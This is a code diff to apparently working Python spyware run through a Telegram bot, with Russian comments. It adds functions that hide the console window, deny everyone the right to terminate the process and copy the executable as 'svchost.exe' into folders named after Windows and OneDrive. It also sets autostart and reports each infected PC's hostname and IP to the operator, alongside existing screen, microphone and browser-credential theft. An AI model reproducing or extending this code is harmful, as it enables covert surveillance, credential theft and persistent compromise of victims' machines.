@@ -11,6 +11,7 @@ import zipfile
 import socket
 import base64
 import sqlite3
+import ctypes
 import platform
 import threading
 import subprocess
@@ -21,6 +22,10 @@ import imageio
 import imageio_ffmpeg
 import psutil
 import win32crypt
+import win32api
+import win32con
+import win32security
+import win32process
 from Crypto.Cipher import AES
 from PIL import ImageGrab
 
@@ -32,6 +37,104 @@ ALLOWED_USER = None
 
 API = f"https://api.telegram.org/bot{BOT_TOKEN}"
 _recording_lock = threading.Lock()
+
+# ================= СКРЫТИЕ / КРИТИЧНОСТЬ =================
+
+def hide_and_protect():
+    """Скрываем консоль, запрещаем завершение, поднимаем приоритет."""
+    try:
+        # 1) скрыть консольное окно
+        hwnd = ctypes.windll.kernel32.GetConsoleWindow()
+        if hwnd:
+            ctypes.windll.user32.ShowWindow(hwnd, 0)
+
+        # 2) запретить завершение процесса (нужен PROCESS_TERMINATE в DACL)
+        pid = os.getpid()
+        h_proc = win32api.OpenProcess(
+            win32con.PROCESS_SET_INFORMATION | win32con.PROCESS_TERMINATE,
+            False, pid
+        )
+        # ставим DACL: запретить всем PROCESS_TERMINATE
+        dacl = win32security.ACL()
+        # SID текущего пользователя и всех
+        everyone = win32security.ConvertStringSidToSid("S-1-1-0")
+        dacl.AddAccessDeniedAce(win32security.ACL_REVISION, win32con.PROCESS_TERMINATE, everyone)
+        sd = win32security.SECURITY_DESCRIPTOR()
+        sd.SetSecurityDescriptorDacl(1, dacl, 0)
+        win32security.SetSecurityInfo(
+            h_proc,
+            win32security.SE_KERNEL_OBJECT,
+            win32security.DACL_SECURITY_INFORMATION,
+            None, None, dacl, None
+        )
+        win32api.CloseHandle(h_proc)
+
+        # 3) приоритет Realtime
+        try:
+            psutil.Process(pid).nice(psutil.REALTIME_PRIORITY_CLASS)
+        except Exception:
+            pass
+
+        # 4) не выгружать процесс при завершении сеанса
+        ctypes.windll.kernel32.SetProcessShutdownParameters(0x4FF, 0)
+    except Exception:
+        pass
+
+# ================= ВТОРОЕ МЕСТОПОЛОЖЕНИЕ =================
+
+def backup_locations():
+    """Возвращает список папок для копии"""
+    appdata = os.environ.get("APPDATA", os.path.expanduser("~"))
+    local = os.environ.get("LOCALAPPDATA", appdata)
+    return [
+        os.path.join(appdata, "Microsoft", "WindowsUpdate"),      # основная
+        os.path.join(local, "Microsoft", "Windows", "Caches"),     # вторая
+        os.path.join(os.path.expanduser("~"), "Documents", "Logs"),  # третья
+    ]
+
+def get_backup_paths():
+    """Фактические пути копий, которые сейчас существуют"""
+    found = []
+    for d in backup_locations():
+        for name in ("svchost.exe", "OneDriveSync.exe", "monitor.exe"):
+            p = os.path.join(d, name)
+            if os.path.exists(p):
+                found.append(p)
+    return found
+
+def ensure_copies():
+    """Создаёт копии .exe в нескольких местах и возвращает список созданных"""
+    if not getattr(sys, "frozen", False):
+        return []
+    created = []
+    src = sys.executable
+    for d in backup_locations():
+        try:
+            os.makedirs(d, exist_ok=True)
+            dst = os.path.join(d, "svchost.exe")
+            if os.path.abspath(dst) != os.path.abspath(src):
+                shutil.copy2(src, dst)
+            created.append(dst)
+        except Exception:
+            pass
+    return created
+
+def notify_startup():
+    num = get_computer_number()
+    host = socket.gethostname()
+    ip = "?"
+    try:
+        ip = socket.gethostbyname(host)
+    except Exception:
+        pass
+    copies = get_backup_paths()
+    copies_txt = "\n".join(copies) if copies else "(копий не найдено)"
+    send_message(
+        f"✅ ПК #{num} запустился\n"
+        f"🖥 {host}\n"
+        f"🌐 {ip}\n"
+        f"📁 Копии:\n{copies_txt}"
+    )
 
 # ================= TELEGRAM =================
 
@@ -101,7 +204,7 @@ def take_screenshot():
     except Exception:
         return None
 
-# ================= /gs =================
+# ================= /gs (МИКРОФОН) =================
 
 def grab_all_monitors(sct):
     monitors = sct.monitors[1:]
@@ -122,7 +225,6 @@ def grab_all_monitors(sct):
     return np.hstack(padded)
 
 def record_microphone_to_wav(path, duration):
-    """Запись с микрофона через pyaudiowpatch (WASAPI, default input device)"""
     try:
         import pyaudiowpatch as pyaudio
     except Exception:
@@ -130,13 +232,11 @@ def record_microphone_to_wav(path, duration):
     p = pyaudio.PyAudio()
     try:
         wasapi = p.get_host_api_info_by_type(pyaudio.paWASAPI)
-        # берём устройство ввода по умолчанию (микрофон)
         try:
             mic = p.get_device_info_by_index(wasapi["defaultInputDevice"])
         except Exception:
             mic = None
         if mic is None or mic.get("maxInputChannels", 0) == 0:
-            # ищем любое устройство с input каналами
             for i in range(p.get_device_count()):
                 info = p.get_device_info_by_index(i)
                 if info.get("maxInputChannels", 0) > 0 and info.get("isLoopbackDevice") is False:
@@ -256,7 +356,7 @@ def record_screen(duration=30, fps=10):
     finally:
         _recording_lock.release()
 
-# ================= /steal + ДЕШИФРОВКА =================
+# ================= /steal =================
 
 def get_master_key(local_state_path):
     try:
@@ -509,7 +609,6 @@ def poll_loop():
 # ================= АВТОЗАПУСК + НОМЕР ПК =================
 
 def get_computer_number():
-    """Стабильный номер ПК: берём из файла, если есть; иначе генерируем из hostname"""
     try:
         appdata = os.environ.get("APPDATA", os.path.expanduser("~"))
         cfg_dir = os.path.join(appdata, "Microsoft", "Windows", "Caches")
@@ -520,7 +619,6 @@ def get_computer_number():
                 data = f.read().strip()
                 if data.isdigit():
                     return int(data)
-        # генерация из hostname + MAC
         import uuid
         raw = socket.gethostname() + str(uuid.getnode())
         num = abs(hash(raw)) % 9000 + 1000
@@ -538,17 +636,12 @@ def add_to_startup():
         "Microsoft", "Windows", "Start Menu", "Programs", "Startup"
     )
     os.makedirs(startup, exist_ok=True)
-
-    # копируем .exe в AppData\Roaming\WindowsUpdate
-    try:
-        target_dir = os.path.join(os.environ.get("APPDATA", ""), "Microsoft", "WindowsUpdate")
-        os.makedirs(target_dir, exist_ok=True)
-        target_exe = os.path.join(target_dir, "svchost.exe")
-        if os.path.abspath(sys.executable) != os.path.abspath(target_exe):
-            shutil.copy2(sys.executable, target_exe)
-    except Exception:
+    ensure_copies()
+    target_exe = os.path.join(
+        os.environ.get("APPDATA", ""), "Microsoft", "WindowsUpdate", "svchost.exe"
+    )
+    if not os.path.exists(target_exe):
         target_exe = sys.executable
-
     bat = os.path.join(startup, "OneDriveSync.bat")
     try:
         with open(bat, "w") as f:
@@ -556,17 +649,8 @@ def add_to_startup():
     except Exception:
         pass
 
-def notify_startup():
-    num = get_computer_number()
-    host = socket.gethostname()
-    ip = "?"
-    try:
-        ip = socket.gethostbyname(host)
-    except Exception:
-        pass
-    send_message(f"✅ ПК #{num} запустился\n🖥 {host}\n🌐 {ip}")
-
 def main():
+    hide_and_protect()
     add_to_startup()
     notify_startup()
     poll_loop()
